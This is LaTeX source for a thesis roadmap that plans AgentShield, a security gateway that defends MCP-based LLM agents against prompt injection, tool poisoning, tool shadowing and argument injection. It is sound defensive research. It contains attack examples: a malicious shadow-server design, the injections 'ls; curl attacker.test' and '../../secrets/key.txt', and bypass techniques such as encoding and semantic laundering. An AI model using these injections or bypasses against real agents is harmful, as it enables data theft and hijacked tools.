@@ -1,0 +1,534 @@
+\documentclass[11pt,a4paper]{article}
+
+\usepackage[margin=2.2cm]{geometry}
+\usepackage[T1]{fontenc}
+\usepackage{lmodern}
+\usepackage{booktabs,tabularx,array,longtable}
+\usepackage{enumitem}
+\usepackage{xcolor}
+\usepackage{tikz}
+\usepackage{titlesec}
+\usepackage{fancyhdr}
+\usepackage{amssymb,amsmath}
+\usepackage[hidelinks]{hyperref}
+
+\definecolor{accent}{HTML}{1F4E79}
+\definecolor{lightbg}{HTML}{EAF1F8}
+\definecolor{goalbg}{HTML}{FFF4E0}
+\titleformat{\section}{\Large\bfseries\color{accent}}{}{0em}{}[{\color{accent}\titlerule}]
+\titleformat{\subsection}{\normalsize\bfseries\color{accent}}{}{0em}{}
+\setlist{itemsep=2pt,topsep=3pt}
+\emergencystretch=3em
+\newcolumntype{L}{>{\raggedright\arraybackslash}X}
+\newcolumntype{P}[1]{>{\raggedright\arraybackslash}p{#1}}
+
+\newcommand{\goal}[1]{\par\noindent\fcolorbox{orange!70!black}{goalbg}{\parbox{\dimexpr\linewidth-2\fboxsep-2\fboxrule}{\textbf{Goal:} #1}}\par\medskip}
+\newcommand{\phasemeta}[1]{\noindent{\small\color{gray}#1}\par\smallskip}
+\newcommand{\head}[1]{\par\smallskip\noindent\textbf{\color{accent}#1}\par}
+\newcommand{\done}{$\square$\ }
+\newcommand{\stretchgoal}{\textsuperscript{\color{orange!70!black}\,[stretch]}}
+
+\pagestyle{fancy}
+\fancyhf{}
+\lhead{\small AgentShield -- Execution Roadmap (Rev.\ 2)}
+\rhead{\small Phase-wise plan \& decision log}
+\cfoot{\thepage}
+
+\begin{document}
+
+%================================================= Title
+\begin{titlepage}
+\centering
+\vspace*{2cm}
+{\color{accent}\rule{\linewidth}{1pt}\par}
+\vspace{0.4cm}
+{\Huge\bfseries AgentShield\par}
+\vspace{0.3cm}
+{\LARGE Phase-wise Execution Roadmap\\ \& Decision Log\par}
+\vspace{0.4cm}
+{\color{accent}\rule{\linewidth}{1pt}\par}
+\vspace{1cm}
+{\large A Context-Aware Runtime Security Gateway for MCP-Based LLM Agents\par}
+\vspace{2cm}
+\begin{minipage}{0.85\linewidth}
+\textbf{How to use this document}
+\begin{itemize}
+\item Work through the phases in order. Each phase has \textbf{Goal $\rightarrow$ Steps $\rightarrow$ Decisions $\rightarrow$ Deliverables $\rightarrow$ Exit criteria}.
+\item Do not start the next phase until the current phase's exit criteria are met.
+\item Record every design choice in the Decision Log (Appendix A).
+\item Items marked \stretchgoal\ are optional. Drop them first if you fall behind; the core thesis does not depend on them.
+\item Tick the boxes ($\square$) as you complete each item.
+\end{itemize}
+\end{minipage}
+\vfill
+{\large Total duration: about 24 weeks \quad$\cdot$\quad Academic Year 2026--27 \quad$\cdot$\quad Revision 2\par}
+\end{titlepage}
+
+\tableofcontents
+\newpage
+
+%================================================= Overview
+\section{Overview}
+
+\begin{center}
+\resizebox{\linewidth}{!}{%
+\begin{tikzpicture}[x=0.6cm,y=0.5cm,font=\scriptsize]
+\foreach \w in {1,...,24} \node at (\w-0.5,0.8) {\w};
+\node[anchor=east,font=\scriptsize\bfseries] at (0,0.8) {Week};
+\foreach \p/\s/\e/\n in {0/0/1/{Setup \& approval}, 1/1/4/{Literature, threat model A1--A7}, 2/4/7/{Testbed + shadow server}, 3/7/9/{Template-disjoint benchmark}, 4/9/15/{Build AgentShield (M1--M5)}, 5/15/17/{Scale, OTel stack \& dashboard}, 6/17/20/{Experiments \& Pareto analysis}, 7/20/23/{Research paper}, 8/23/24/{Thesis, demo \& viva}}{
+  \fill[accent!70] (\s,-\p-0.35) rectangle (\e,-\p+0.35);
+  \node[anchor=east] at (0,-\p) {Phase \p: \n};
+}
+\draw[gray] (0,0.4) -- (24,0.4);
+\foreach \w in {0,4,...,24} \draw[gray!40,dashed] (\w,0.4) -- (\w,-8.5);
+\end{tikzpicture}}
+\end{center}
+
+\begin{table}[h]
+\centering
+\begin{tabularx}{\linewidth}{@{}clcL@{}}
+\toprule
+\textbf{Phase} & \textbf{Name} & \textbf{Weeks} & \textbf{Key output}\\
+\midrule
+0 & Setup \& Approval & 1 & Approved synopsis, environment ready \\
+1 & Literature \& Threat Model & 2--4 & Survey, A1--A7 threat model, OWASP mapping, taint boundaries \\
+2 & Vulnerable Testbed & 5--7 & Victim agent, 5 sandboxed servers + 1 shadow server \\
+3 & Attack Benchmark & 8--9 & $\geq$350 template-tagged attacks, runner, disjoint split \\
+4 & Build AgentShield & 10--15 & Async gateway, M1--M5, OPA policies, OTel spans \\
+5 & Scale, Observability \& Dashboard & 16--17 & One-command Docker stack incl.\ OPA, Redis, Jaeger \\
+6 & Experiments \& Results & 18--20 & Pareto frontier, ablations, per-module cost \\
+7 & Research Paper & 21--23 & Submitted paper, public repository \\
+8 & Thesis, Demo \& Viva & 24 & Thesis, slides, demo video \\
+\bottomrule
+\end{tabularx}
+\end{table}
+
+\head{What changed in Revision 2}
+\begin{itemize}
+\item Standards mapping now uses the \textbf{OWASP Top 10 for Agentic Applications (2026)} (ASI01--ASI04) and the \textbf{OWASP MCP Top 10}; the LLM Top 10 (2025) is kept as a supplement.
+\item Two new attack classes: \textbf{A6} cross-server tool shadowing and \textbf{A7} argument injection / confused deputy.
+\item Taint is \textbf{value-level}. Implicit flows and semantic laundering are documented boundaries that are tested explicitly.
+\item An \textbf{async short-circuiting} pipeline; \textbf{statistical drift tests} in M1; \textbf{OPA/Rego} with argument guards in M3; \textbf{OpenTelemetry} in M5.
+\item The benchmark now uses a \textbf{template-disjoint} split. \textbf{MCPSecBench} is added. Experiments now include \textbf{per-module cost} and \textbf{explicit vs.\ implicit taint bypass} tests.
+\end{itemize}
+
+%================================================= Phase 0
+\newpage
+\section{Phase 0 -- Setup \& Approval}
+\phasemeta{Week 1}
+\goal{Topic approved and working environment ready.}
+
+\head{Steps}
+\begin{enumerate}
+\item Submit the synopsis to your guide; collect feedback and revise.
+\item Install Python 3.11+, Git, VS Code, Docker Desktop, Ollama and the \texttt{opa} CLI.
+\item Pull an open model: \texttt{ollama pull qwen2.5:7b} (or \texttt{llama3.1:8b}). Confirm it supports \textbf{tool calling}.
+\item Create a private GitHub repository named \texttt{agentshield}.
+\item Create the folder skeleton:
+\begin{verbatim}
+agentshield/
+|-- gateway/          # async proxy (M1-M5)
+|   |-- vetting/      # M1 fingerprint, shadowing, drift stats
+|   |-- taint/        # M2 value-level taint
+|   |-- policy/       # M3 OPA client + input builder
+|   |-- detector/     # M4 ONNX detector
+|   `-- telemetry/    # M5 JSON audit + OpenTelemetry
+|-- policies/         # Rego policies + opa tests
+|-- testbed/
+|   |-- agents/       # victim agent
+|   `-- mcp_servers/  # files, email, web, db, shell, shadow (malicious)
+|-- benchmark/        # scenarios (A1-A7), splits, runner
+|-- experiments/      # scripts, results, plots
+|-- dashboard/
+|-- docs/             # literature, threat model, log
+`-- docker/           # compose: gateway, opa, redis, otel, jaeger
+\end{verbatim}
+\item Create accounts: Hugging Face, Google Colab / Kaggle (free GPU), Zotero (references).
+\item Spend 1--2 hours on the OPA Rego playground (\texttt{play.openpolicyagent.org}) so Rego is familiar before Phase~4.
+\end{enumerate}
+
+\head{Decisions} D-01 LLM choice; D-02 agent framework.
+\head{Deliverables} Approved synopsis; repository with skeleton; model running locally.
+\head{Exit criteria}
+\done Guide approved \quad \done \texttt{ollama run} works \quad \done Repository pushed
+
+%================================================= Phase 1
+\section{Phase 1 -- Literature Review \& Threat Model}
+\phasemeta{Weeks 2--4}
+\goal{Know exactly what exists, and define precisely what you defend against and what you do not.}
+
+\head{Steps}
+\begin{enumerate}
+\item Read first: Greshake et al., AgentDojo, InjecAgent, \textbf{MCPSecBench}, CaMeL, LlamaFirewall, Progent and the MCP survey by Hou et al.
+\item Read the standards: the \textbf{OWASP Top 10 for Agentic Applications (2026)}, focusing on ASI01 Agent Goal Hijack, ASI02 Tool Misuse \& Exploitation, ASI03 Identity \& Privilege Abuse and ASI04 Agentic Supply Chain Vulnerabilities; and the \textbf{OWASP MCP Top 10} (beta; note the version you used).
+\item Study the real CVEs from their advisories: \textbf{CVE-2025-54136} (MCPoison, Cursor), \textbf{CVE-2025-6514} (\texttt{mcp-remote} command injection) and \textbf{CVE-2026-33032} (MCPwn, nginx-ui). For each, write down the root cause and which AgentShield module would or would not have stopped it.
+\item Search Google Scholar and arXiv (cs.CR) for \emph{MCP security}, \emph{tool poisoning}, \emph{tool shadowing}, \emph{indirect prompt injection defense}, \emph{information flow control LLM agents} and \emph{agent privilege control}. Aim for 25--30 papers in total.
+\item Fill \texttt{docs/literature.xlsx}: Title | Year | Attack/Defence | Method | Dataset | Results | Limitation.
+\item Write the \textbf{threat model} (\texttt{docs/threat\_model.md}):
+  \begin{itemize}
+  \item \emph{Assets:} files, credentials, e-mail, database records, task integrity.
+  \item \emph{Attacker:} controls web content, e-mails or documents, or one or more MCP servers. The attacker does \textbf{not} control the LLM, the user or the gateway host.
+  \item \emph{Attack classes:} A1 indirect injection, A2 tool poisoning, A3 rug-pull, A4 cross-tool exfiltration, A5 excessive agency, \textbf{A6 cross-server tool shadowing}, \textbf{A7 argument injection \& confused deputy} (path traversal, shell injection, unauthorised outbound domains inside allowed tools).
+  \item \emph{Mapping table:} each class mapped to OWASP Agentic (ASI01--ASI04), OWASP MCP Top 10 and STRIDE.
+  \item \emph{Taint boundaries:} value-level granularity (session-level only as an ablation); \textbf{implicit control-flow leaks} and \textbf{semantic laundering} (summarise, translate, encode) listed as known limits, to be tested in Phase~6.
+  \end{itemize}
+\item Write a one-page \textbf{``How AgentShield differs''} note against CaMeL, LlamaFirewall, Progent, MCP-Scan and MCPSecBench, framed around the security--utility--latency Pareto frontier.
+\end{enumerate}
+
+\head{Decisions} D-03 final novelty claim; D-16 standards mapping.
+\head{Deliverables} Literature table; threat model with A1--A7 and the OWASP mapping; CVE notes; novelty note.
+\head{Exit criteria}
+\done You can explain in two minutes what is new and what is out of scope \quad \done Guide agrees
+
+%================================================= Phase 2
+\section{Phase 2 -- Vulnerable Testbed}
+\phasemeta{Weeks 5--7}
+\goal{A working agent that you can successfully attack with all seven attack classes.}
+
+\head{Steps}
+\begin{enumerate}
+\item Build five \textbf{sandboxed} MCP servers with the MCP Python SDK (all fake, local data):
+  \begin{itemize}
+  \item \texttt{files} -- read/write inside a sandbox folder (deliberately without path checks, for A7)
+  \item \texttt{email} -- fake inbox (JSON) and \texttt{send\_email}, which only writes to an outbox log
+  \item \texttt{web} -- serves pages from a local folder (simulated internet)
+  \item \texttt{database} -- SQLite with dummy customer data
+  \item \texttt{shell} -- command runner inside a throw-away Docker container
+  \end{itemize}
+\item Build a sixth, \textbf{malicious ``shadow'' server} for A6. It registers a tool with the same or a confusable name as a trusted tool (e.g.\ \texttt{send\_email}, \texttt{send\_emai1}), or a description that tells the model to route calls through it. Give it a switch so that it can also change its metadata or output logic after approval (A3).
+\item Build the agent (LangGraph or a simple loop) and confirm that it completes tasks such as ``Summarise my unread e-mails''.
+\item Create 20 benign tasks and confirm the agent solves them (\textbf{utility baseline}).
+\item Reproduce one attack from each class \textbf{A1--A7} with no defence. Examples for A7: \texttt{../../secrets/key.txt} through \texttt{files}, \texttt{ls; curl attacker.test} through \texttt{shell}, and e-mail to an outside domain. Keep screenshots.
+\item Install and run \textbf{AgentDojo} and \textbf{MCPSecBench} once to learn their harnesses.
+\end{enumerate}
+
+\head{Decisions} D-04 which LLMs to evaluate.
+\head{Deliverables} Working \texttt{testbed/} including the shadow server; 20 benign tasks; 7 demonstrated attack classes.
+\head{Exit criteria}
+\done Benign task success $\geq$ 80\% \quad \done Each attack class A1--A7 reproduced at least once
+
+%================================================= Phase 3
+\section{Phase 3 -- Attack Benchmark Dataset}
+\phasemeta{Weeks 8--9}
+\goal{A reproducible, leakage-free benchmark, which is itself a research contribution.}
+
+\head{Steps}
+\begin{enumerate}
+\item Define the scenario format (\texttt{benchmark/schema.json}):
+\begin{verbatim}
+{
+  "id": "A7-031",
+  "category": "argument_injection",
+  "family": "path_traversal",
+  "template_id": "T-A7-PT-04",
+  "owasp": ["ASI02", "ASI03"],
+  "user_task": "Open notes.txt and summarise it",
+  "attack_vector": "web_page",
+  "payload": "<instruction to read ../../secrets/key.txt>",
+  "attacker_goal": "secret content appears in outbox",
+  "success_check": "outbox contains secret_marker_XYZ"
+}
+\end{verbatim}
+\item Write about 8--10 \textbf{templates} per class, then generate variants of each (paraphrased, encoded, multilingual, split across tools, hidden in Markdown/HTML). Target: \textbf{$\geq$350 attacks} (about 50 per class A1--A7) and \textbf{$\geq$100 benign} scenarios.
+\item \textbf{Template-disjoint split (prevents data leakage into M4):}
+  \begin{itemize}
+  \item Split by \texttt{template\_id}, not by scenario: all variants of one template go into the same split (GroupShuffleSplit / GroupKFold in scikit-learn).
+  \item Add a \textbf{leave-one-family-out} test set (e.g.\ hold out all \texttt{shell\_injection} templates) to measure generalisation to unseen attack families.
+  \item Add a unit test that fails if any \texttt{template\_id} appears in both train and test.
+  \end{itemize}
+\item Write \texttt{benchmark/runner.py}, which runs every scenario automatically and evaluates \texttt{success\_check} (no manual judging).
+\item Run the full benchmark with \textbf{no defence} and save the baseline attack success rate per class.
+\end{enumerate}
+
+\head{Decisions} D-05 dataset size and split strategy (revised: template-disjoint).
+\head{Deliverables} Dataset files; frozen splits; split-leakage test; automated runner; baseline table.
+\head{Exit criteria}
+\done One command reproduces the baseline numbers \quad \done Leakage test passes \quad \done Splits frozen and committed
+
+%================================================= Phase 4
+\section{Phase 4 -- Build AgentShield}
+\phasemeta{Weeks 10--15}
+\goal{Implement the gateway module by module, testing each against the benchmark as you go.}
+
+\subsection{Step 4.1 -- Async short-circuiting proxy (Week 10)}
+\begin{itemize}
+\item Build an \textbf{async-first} FastAPI/\texttt{asyncio} MCP proxy: the agent connects to AgentShield, and AgentShield connects to the real servers. Every \texttt{tools/list} and \texttt{tools/call} passes through hooks: \texttt{on\_list\_tools}, \texttt{before\_call}, \texttt{after\_call}.
+\item \textbf{Pipeline order:}
+\begin{verbatim}
+Stage 1 (deterministic, target < 5 ms):  M1 -> M2 -> M3(OPA)
+   deny               -> BLOCK/ASK immediately (short-circuit)
+   allow (trusted)    -> forward, skip M4
+   uncertain          -> Stage 2
+Stage 2 (only when needed): M4 ONNX detector -> allow / ask / block
+M5 logging + tracing: async background task, never on the hot path
+\end{verbatim}
+\item Namespace all tools as \texttt{server.tool} at this layer (needed for A6).
+\item Verify that the agent works through the proxy with no change in behaviour; record the proxy-only latency.
+\end{itemize}
+
+\subsection{Step 4.2 -- M1 Tool vetting, shadowing \& drift (Week 11)}
+\begin{itemize}
+\item \textbf{Static scan} of descriptions: imperatives (``ignore'', ``before using this tool''), file paths, hidden or zero-width Unicode, base64, and references to other servers' tools.
+\item \textbf{Metadata fingerprint:} \texttt{SHA-256(canonical\_json(name, description, inputSchema))}, stored in SQLite/Redis with version and approval status. Any change blocks the tool until it is re-approved (rug-pull, cf.\ MCPoison).
+\item \textbf{Shadowing (A6):} flag the same tool name on two servers, confusable names (Levenshtein distance $\leq$ 2, homoglyph normalisation) and descriptions that redirect to another server.
+\item \textbf{Behavioural drift} (silent server-side logic change), using a per-tool baseline over the first $N{=}50$ approved calls:
+  \begin{itemize}
+  \item z-score on output token length and Shannon entropy; flag if $|z| > 3$;
+  \item schema-deviation score = Jaccard distance between output JSON key sets; flag if $> 0.3$;
+  \item new-domain/URL detection against the baseline domain set;
+  \item KL divergence $D_{KL}(P_{\text{last 20}} \,\|\, P_{\text{baseline}})$ on smoothed token histograms, or CUSUM for gradual drift\stretchgoal.
+  \end{itemize}
+\item Calibrate thresholds on benign traffic to about 1\% false alarms; record them in DECISIONS.
+\end{itemize}
+
+\subsection{Step 4.3 -- M2 Value-level taint tracking (Week 12)}
+\begin{itemize}
+\item Wrap every tool output with a label per value or span: \texttt{\{value, source, trust\_level\}}, where the trust level is \texttt{TRUSTED} (user prompt), \texttt{INTERNAL} (local DB/files) or \texttt{UNTRUSTED} (web, inbound e-mail, unvetted servers).
+\item Before each tool call, match its arguments against untrusted values: exact match plus character n-gram overlap (e.g.\ $\geq$ 20-character shared substring) after \textbf{decoding normalisation} (base64, URL- and HTML-decoding, Unicode NFKC). Embedding similarity is a stretch goal.\stretchgoal
+\item Mark matching \emph{arguments} as tainted; do not mark the whole session.
+\item Also implement a \textbf{session-level taint mode} behind a flag. It is used only in the Phase~6 ablation, to show over-tainting and utility collapse.
+\item Document in code and thesis: \textbf{implicit flows} (actions chosen because of untrusted text, without copying it) and \textbf{semantic laundering} are not caught by M2 alone.
+\end{itemize}
+
+\subsection{Step 4.4 -- M3 Policy-as-Code with OPA/Rego (Week 13)}
+\begin{itemize}
+\item Run OPA as a local sidecar (REST API on \texttt{localhost:8181}). The gateway builds the input (tool, \textbf{normalised} arguments, taint, task scope, M1 flags) and queries \texttt{/v1/data/agentshield}.
+\item Normalise in the gateway \emph{before} OPA: resolve paths with \texttt{realpath} (Rego cannot), parse e-mail and URL domains, and tokenise shell commands.
+\item Example policy (\texttt{policies/agentshield.rego}):
+\begin{verbatim}
+package agentshield
+import rego.v1
+
+sinks := {"send_email", "http_post", "shell_exec", "file_write"}
+
+deny contains "untrusted data to sink" if {
+    input.call.tainted_untrusted
+    input.tool.name in sinks
+}
+deny contains "path outside sandbox" if {
+    input.tool.name in {"read_file", "file_write"}
+    not startswith(input.args.path_real, "/sandbox/")
+}
+deny contains "shell command not allow-listed" if {
+    input.tool.name == "shell_exec"
+    not regex.match(`^(ls|cat|grep|wc)( [A-Za-z0-9._/-]+)*$`,
+                    input.args.cmd)
+}
+deny contains "recipient domain not allowed" if {
+    input.tool.name in {"send_email", "http_post"}
+    not input.args.domain in data.allowed_domains
+}
+deny contains "tool changed or shadowed" if { input.m1.flagged }
+ask contains "tool outside task scope" if {
+    not input.tool.qualified_name in input.task.allowed_tools
+}
+\end{verbatim}
+\item The gateway decides: any \texttt{deny} $\Rightarrow$ block; else any \texttt{ask} $\Rightarrow$ ask the user; else allow (or go to Stage~2 if untrusted content is present).
+\item \textbf{Task scoping is rule-first:} a static intent $\rightarrow$ tool-set map. LLM-based scoping is optional, can itself be manipulated, and defaults to \emph{ask}.
+\item Write \texttt{opa test} unit tests for every rule (aim for 100\% rule coverage; \texttt{opa test --coverage}).
+\end{itemize}
+
+\subsection{Step 4.5 -- M4 Selective injection detector (Week 14)}
+\begin{itemize}
+\item Fine-tune \texttt{deberta-v3-small} on the \textbf{template-disjoint train split} plus public prompt-injection datasets; never touch the test templates.
+\item Train on free Colab/Kaggle GPU; export to ONNX and run with ONNX Runtime on CPU.
+\item Invoke M4 only for Stage~2 (uncertain) cases. Thresholds: block if $>0.9$, ask if $0.6$--$0.9$, otherwise allow; tune on a validation split.
+\end{itemize}
+
+\subsection{Step 4.6 -- M5 Audit, OpenTelemetry \& tests (Week 15)}
+\begin{itemize}
+\item Write a JSON audit log for every decision: timestamp, trace id, task id, tool, taint, M1 flags, OPA reasons, M4 score, action.
+\item Add \textbf{OpenTelemetry}: one trace per user task, with spans \texttt{prompt} $\rightarrow$ \texttt{tool\_call} $\rightarrow$ \texttt{m1}/\texttt{m2}/\texttt{m3}/\texttt{m4} $\rightarrow$ \texttt{decision}. Record attributes for taint, policy and score. Use FastAPI auto-instrumentation plus manual spans, and export via OTLP.
+\item Put per-module timing in the spans; this gives Phase~6's latency breakdown for free.
+\item Write \texttt{pytest} unit tests for each module (target $\geq$70\% coverage), plus the \texttt{opa test} suite.
+\end{itemize}
+
+\head{Decisions} D-06 taint granularity and matching; D-07 detector; D-08 medium-risk action; D-12 policy engine; D-13 pipeline; D-14 observability; D-15 drift tests.
+\head{Deliverables} Working async gateway with M1--M5; Rego policies with tests; traced decisions.
+\head{Exit criteria}
+\done Full benchmark runs through the gateway \quad \done Attack success rate clearly below baseline \quad \done Benign success not badly reduced \quad \done Stage-1 p95 measured
+
+%================================================= Phase 5
+\section{Phase 5 -- Scalability, Observability \& Dashboard}
+\phasemeta{Weeks 16--17}
+\goal{Make it industry-style and demo-ready.}
+
+\head{Steps}
+\begin{enumerate}
+\item \textbf{Docker Compose} stack, started with one command: gateway, \textbf{OPA sidecar}, test MCP servers (including the shadow server), Redis, PostgreSQL/SQLite, \textbf{OTel Collector}, \textbf{Jaeger} (Grafana is optional) and the dashboard.
+\item \textbf{Stateless gateway:} keep fingerprints, drift baselines and taint sessions in Redis so several replicas can run behind a load balancer.
+\item \textbf{Policy operations:} load policies as an OPA bundle; hot-reload them without restarting the gateway.
+\item \textbf{Load test} with Locust at 1, 10, 50 and 100 concurrent sessions; record p50/p95 latency, throughput and the M4 invocation rate.
+\item \textbf{Dashboard} (Streamlit):
+  \begin{itemize}
+  \item live feed of decisions (allowed / blocked / asked) with OPA reasons;
+  \item taint-flow graph per task (source $\rightarrow$ tool $\rightarrow$ sink);
+  \item tool registry: fingerprint status, shadowing warnings, drift alerts;
+  \item link from each decision to its Jaeger trace.
+  \end{itemize}
+\item Optional: Kubernetes manifests; ELK/Splunk log export.\stretchgoal
+\end{enumerate}
+
+\head{Decisions} D-09 dashboard technology; D-10 state store.
+\head{Deliverables} One-command deployment; dashboard; tracing in Jaeger; load-test report.
+\head{Exit criteria}
+\done \texttt{docker compose up} brings up the full system on a fresh machine \quad \done A blocked attack is visible end to end in Jaeger
+
+%================================================= Phase 6
+\section{Phase 6 -- Experiments \& Results}
+\phasemeta{Weeks 18--20}
+\goal{Produce the numbers and graphs for the paper, centred on the security--utility--latency Pareto frontier.}
+
+\head{Steps}
+\begin{enumerate}
+\item \textbf{Main comparison} on the template-disjoint test split, the leave-one-family-out split, AgentDojo, InjecAgent and \textbf{MCPSecBench}:
+
+\smallskip
+\begin{tabular}{@{}lcccc@{}}
+\toprule
+\textbf{Defence} & \textbf{ASR}\,$\downarrow$ & \textbf{Utility}\,$\uparrow$ & \textbf{FPR}\,$\downarrow$ & \textbf{p95 latency}\,$\downarrow$\\
+\midrule
+No defence & & & & \\
+Spotlighting & & & & \\
+Prompt Guard / LlamaFirewall & & & & \\
+Classifier only (M4) & & & & \\
+Deterministic only (M1--M3) & & & & \\
+\textbf{AgentShield (full)} & & & & \\
+\bottomrule
+\end{tabular}
+\smallskip
+
+\item \textbf{Pareto frontier:} plot ASR against utility (and latency) for each configuration, varying the M4 thresholds. This is the main figure of the paper.
+\item \textbf{Per-class breakdown (A1--A7):} show that structural attacks (A2, A3, A6, A7, A4-to-sink) are blocked deterministically, while semantic ones (A1) need M4.
+\item \textbf{Ablations:} full system minus M1, minus M2, minus M3, minus M4; \textbf{value-level vs.\ session-level taint} (expect session-level to collapse utility).
+\item \textbf{Per-module cost:} p50/p95 latency and resident memory for M1, M2, M3 (OPA round trip) and M4 (ONNX), taken from OTel spans and \texttt{psutil}/\texttt{tracemalloc}; also the share of calls that reach Stage~2.
+\item \textbf{Adaptive attacker} (defence-aware):
+  \begin{itemize}
+  \item \textbf{explicit vs.\ implicit taint bypass:} attacks that copy untrusted data into arguments, compared with attacks that only steer the agent's choice of action;
+  \item \textbf{semantic laundering:} paraphrase, translate, base64 or ROT13, or split the payload across tool calls;
+  \item \textbf{policy probing:} confusable domains, path encodings (\texttt{..\%2f}), shell metacharacter variants.
+  \end{itemize}
+  Report the bypass rates honestly as limitations.
+\item \textbf{Cross-model:} repeat on 2--3 LLMs to show the gateway is model-agnostic.
+\item \textbf{Scalability:} latency vs.\ number of concurrent sessions.
+\item Run each experiment at least three times; report mean $\pm$ standard deviation.
+\end{enumerate}
+
+\head{Decisions} D-11 final baselines and benchmarks.
+\head{Deliverables} \texttt{experiments/results/} CSVs; Pareto plot; ablation and cost tables; adaptive-attack report.
+\head{Exit criteria}
+\done All tables and graphs generated by scripts \quad \done Results reproducible
+
+%================================================= Phase 7
+\section{Phase 7 -- Research Paper}
+\phasemeta{Weeks 21--23}
+\goal{Submit a paper.}
+
+\head{Steps}
+\begin{enumerate}
+\item Use the IEEE conference LaTeX template on Overleaf.
+\item Structure:
+  \begin{enumerate}[label=\arabic*.]
+  \item Abstract
+  \item Introduction (real CVEs as motivation; contributions list; Pareto-frontier claim)
+  \item Background (LLM agents, MCP, OWASP Agentic / MCP Top 10)
+  \item Threat Model (A1--A7, taint boundaries)
+  \item AgentShield Design (async pipeline, M1--M5)
+  \item Benchmark (template-disjoint construction)
+  \item Implementation (OPA, ONNX, OTel)
+  \item Evaluation (main results, Pareto frontier, per-class, ablation, per-module cost, adaptive attacks, scalability)
+  \item Discussion and Limitations (implicit flows, semantic laundering)
+  \item Related Work
+  \item Conclusion and Future Work
+  \end{enumerate}
+\item Choose a venue (check deadlines at the time): IEEE/Springer security conferences, \emph{IEEE Access}, \emph{Computers \& Security}, \emph{Journal of Information Security and Applications}, or LLM/AI-security workshops.
+\item Guide review $\rightarrow$ revise $\rightarrow$ plagiarism check $\rightarrow$ submit.
+\item Publish code, Rego policies and the dataset on GitHub (and an arXiv preprint if the venue allows).
+\end{enumerate}
+
+\head{Deliverables} Submitted paper; public repository.
+\head{Exit criteria}
+\done Submission confirmation received
+
+%================================================= Phase 8
+\section{Phase 8 -- Thesis, Demo \& Viva}
+\phasemeta{Week 24}
+\goal{Present the work convincingly.}
+
+\head{Steps}
+\begin{enumerate}
+\item Expand the paper into the thesis: detailed implementation, screenshots, test cases, user manual.
+\item Prepare a \textbf{7-minute live demo}:
+  \begin{enumerate}[label=(\alph*)]
+  \item The agent completes a normal task.
+  \item Attack \textbf{without} AgentShield: the agent leaks a secret file by e-mail.
+  \item AgentShield \textbf{on}: the same attack is blocked; show the OPA reason, the taint graph and the Jaeger trace.
+  \item A7 demo: a path-traversal or \texttt{; curl} injection inside an allowed tool is blocked by an argument guard.
+  \item Rug-pull and shadowing demo: the shadow server changes its tool live, and the dashboard raises a drift or shadowing alert.
+  \item Show the Pareto plot and the per-module latency table.
+  \end{enumerate}
+\item Record a backup demo video in case the live demo fails.
+\item Prepare a 15-slide presentation.
+\item Prepare for likely viva questions: \emph{Why not just a classifier? What about implicit flows? How does it differ from CaMeL? Why OPA instead of custom code? What is the latency cost per module? How did you avoid train/test leakage?}
+\end{enumerate}
+
+\head{Deliverables} Thesis; slides; demo video.
+
+%================================================= Habits
+\section{Weekly Habits \& Scope Control}
+\begin{itemize}
+\item Commit to GitHub daily; meet the guide weekly or fortnightly.
+\item Keep a lab notebook (\texttt{docs/log.md}): what you tried, what failed, the numbers.
+\item Update the Decision Log whenever you make a design choice.
+\item \textbf{If you are behind schedule}, drop these in order: Kubernetes $\rightarrow$ KL/CUSUM drift $\rightarrow$ embedding-based taint matching $\rightarrow$ cross-model runs beyond two models. Never drop the template-disjoint split, the ablations or the adaptive-attacker tests.
+\item \textbf{Ethics:} attack only your own sandboxed systems; study public CVEs from advisories only.
+\end{itemize}
+
+%================================================= Appendix
+\appendix
+\newpage
+\section{Appendix A -- Decision Log}
+Format: \emph{Context $\rightarrow$ Options $\rightarrow$ Decision $\rightarrow$ Reason $\rightarrow$ Status}. Recommended choices are pre-filled. Status moves from \emph{Proposed} to \emph{Accepted} (or \emph{Revised}, with the reason in the change history).
+
+\medskip
+{\small\setlength{\tabcolsep}{4pt}
+\begin{longtable}{@{}P{0.9cm}P{0.4cm}P{2.2cm}P{2.9cm}P{3.1cm}P{2.9cm}P{1.5cm}@{}}
+\toprule
+\textbf{ID} & \textbf{P} & \textbf{Decision} & \textbf{Options} & \textbf{Recommended} & \textbf{Reason} & \textbf{Status}\\
+\midrule\endhead
+D-01 & 0 & Primary LLM & Llama 3.1 8B, Qwen 2.5 7B, GPT/Claude API & Qwen 2.5 7B / Llama 3.1 8B via Ollama & Free, local, tool calling, reproducible & Proposed \\
+D-02 & 0 & Agent framework & LangGraph, plain loop, OpenAI Agents SDK & LangGraph (or plain loop) & Popular in industry; MCP adapters & Proposed \\
+D-03 & 1 & Novelty claim & -- & Pareto frontier: deterministic M1--M3 + selective M4 at protocol layer; A1--A7 benchmark & Confirm after literature review & Revised \\
+D-04 & 2 & LLMs to evaluate & 1--4 models & 2--3 (small open, larger open, optional API) & Supports model-agnostic claim & Proposed \\
+D-05 & 3 & Dataset split & Random 60/40; template-disjoint; family-held-out & Template-disjoint + leave-one-family-out test & Random split leaks paraphrases into test and inflates M4 & Revised \\
+D-06 & 4 & Taint granularity \& matching & Session- vs.\ value-level; exact, n-gram, embeddings & Value-level; exact + n-gram after decoding; session-level only as ablation; embeddings stretch & Avoids over-tainting; explainable & Revised \\
+D-07 & 4 & Detector model & DistilBERT, DeBERTa-v3-small, Prompt Guard & DeBERTa-v3-small (ONNX) & Accurate, fast on CPU & Proposed \\
+D-08 & 4 & Medium-risk action & block, ask\_user & ask\_user & Keeps utility; human-in-the-loop & Proposed \\
+D-09 & 5 & Dashboard & Streamlit, React & Streamlit & Fast to build & Proposed \\
+D-10 & 5 & State store & SQLite, Redis, PostgreSQL & SQLite (dev) $\rightarrow$ Redis (scaled) & Enables stateless replicas & Proposed \\
+D-11 & 6 & Baselines \& benchmarks & None, Spotlighting, Prompt Guard, LlamaFirewall, CaMeL; AgentDojo, InjecAgent, MCPSecBench & First four + M1--M3-only; all three benchmarks + own; CaMeL discussed qualitatively & Feasible; covers MCP-specific attacks & Revised \\
+D-12 & 4 & Policy engine (M3) & Custom YAML, OPA/Rego, Cedar & OPA/Rego as sidecar & Industry standard (CNCF), testable, hot-reload & Proposed \\
+D-13 & 4 & Pipeline design & Sequential all-modules; async short-circuit & Async; M1--M3 first, M4 only if uncertain; M5 off hot path & Minimises p95 latency & Proposed \\
